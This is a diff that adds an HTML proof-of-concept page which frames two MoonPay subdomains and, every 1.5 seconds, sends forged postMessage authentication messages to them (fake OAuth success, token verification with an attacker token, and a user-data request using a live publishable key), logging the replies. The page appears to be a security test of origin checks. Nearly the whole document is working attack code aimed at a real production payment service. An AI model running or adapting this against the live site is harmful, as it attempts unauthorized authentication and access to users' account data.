@@ -1,0 +1,39 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>Forged postMessage test vs x-trade.moonpay.com and x-iframe.moonpay.com</title></head>
+<body>
+<h1>Attacker-origin forged postMessage test</h1>
+<p>This page frames x-trade.moonpay.com and x-iframe.moonpay.com and sends forged messages to them, logging every reply. It demonstrates whether messages sent from a non-whitelisted origin are accepted.</p>
+<pre id="log" style="white-space:pre-wrap"></pre>
+<iframe id="xt" src="https://x-trade.moonpay.com/?token=forged_token_123" width="480" height="320"></iframe>
+<iframe id="xi" src="https://x-iframe.moonpay.com/" width="480" height="320"></iframe>
+<script>
+var logEl = document.getElementById('log');
+function log(){ var s = Array.prototype.join.call(arguments,' '); logEl.textContent += s + '\n'; }
+window.addEventListener('message', function(e){
+  var d; try { d = JSON.stringify(e.data); } catch(err) { d = String(e.data); }
+  log('MSG from', e.origin, (d||'').slice(0,600));
+});
+var pk = 'moon_pk_live_0ae6cc8e21d1a993d04179b82088cf1f';
+var xi = document.getElementById('xi');
+var xt = document.getElementById('xt');
+var xtLoaded = false, xiLoaded = false;
+xt.addEventListener('load', function(){ xtLoaded = true; log('x-trade iframe load event'); });
+xi.addEventListener('load', function(){ xiLoaded = true; log('x-iframe iframe load event'); });
+setInterval(function(){
+  if (xtLoaded) {
+    try {
+      xt.contentWindow.postMessage({id:'22222222-2222-4222-8222-222222222222', type:'auth', method:'CLOSE', payload:{}}, '*');
+      xt.contentWindow.postMessage({type:'OAUTH_SUCCESS', provider:'google', data:{forged:true, accessToken:'attacker-forged-token'}}, '*');
+      xt.contentWindow.postMessage({id:'33333333-3333-4333-8333-333333333333', type:'auth', method:'OAUTH_SUCCESS', payload:{success:true, data:{forged:true}}}, '*');
+    } catch(err) { log('xt post err', err); }
+  }
+  if (xiLoaded) {
+    try {
+      xi.contentWindow.postMessage({id:'11111111-1111-4111-8111-111111111111', type:'auth', method:'VERIFY_OAUTH', payload:{publishableKey:pk, token:'forged-token-from-attacker'}}, '*');
+      xi.contentWindow.postMessage({id:'44444444-4444-4444-8444-444444444444', type:'auth', method:'GET_USER', payload:{publishableKey:pk}}, '*');
+    } catch(err) { log('xi post err', err); }
+  }
+}, 1500);
+</script>
+</body></html>
